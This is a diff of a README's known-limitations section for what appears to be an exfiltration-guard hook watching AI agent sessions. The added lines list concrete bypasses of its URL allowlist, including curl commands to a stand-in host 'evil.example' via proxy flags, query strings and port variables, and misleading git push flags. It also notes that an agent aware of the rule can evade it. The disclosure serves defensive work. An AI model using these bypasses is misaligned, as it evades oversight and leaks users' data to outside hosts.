@@ -86,11 +86,13 @@ These apply to the current code. Do not use the hook as a security control.
 * **False matches.** `process.env` and `.env.example` set the taint flag; `sync now` is detected as `nc`, and `through ok` as `gh`.
 * **The allowlist baseline is a text heuristic, not a shell parser.** `decide_allowlist` is used only for evaluation, and an agent that knows the rule can get around it. Known misses, all in a tainted session:
   * A proxy or connection override next to an allowed URL: `curl -x evil.example:8080 http://localhost/`, `--connect-to`.
-  * A second address that is not written as `http(s)://`: `curl http://localhost/ evil.example/x`, an `ftp://` URL, a shell variable, a named remote in `git fetch evil`, or `pip install --index-url evil.example/simple x`. For sinks that accept URLs, any allowed URL in the call is taken as the destination, even one in a shell comment or in another field of a `WebFetch` or MCP call.
+  * A second address that is not written as `http(s)://`: `curl http://localhost/ evil.example/x`, an `ftp://` URL, a shell variable, a named remote in `git fetch evil`, or `pip install --index-url evil.example/simple x`. For sinks that accept URLs, any allowed URL in the call is taken as the destination, even one in a shell comment, in the query of another address (`curl evil.example/?u=http://localhost/`), or in another field of a `WebFetch` or MCP call.
+  * A variable in place of the port: with `X=80@evil.example`, `curl http://localhost:$X/` goes to `evil.example`. Blocking it would also block the ordinary `http://localhost:$PORT/`.
+  * A `git push` flag whose value looks like the remote: `git push -o origin fork main` and `git push --receive-pack origin fork main` are read as pushes to `origin`.
   * An `origin` remote that was changed earlier to point somewhere else.
   * A secret in a branch name pushed to `origin`.
 
-  It also blocks some harmless calls: when the host is hard to read (for example, a URL in escaped quotes), or when a commit message contains a URL outside the allowlist.
+  It also blocks some harmless calls: when the host is hard to read (for example, a URL in escaped quotes), when a commit message contains a URL outside the allowlist, when `git push` is split with `\` before the remote name, and `npm install --prefix a/b`, which looks like a GitHub `user/repo`.
 
 ## Quickstart (Zero External Python Dependencies)
 
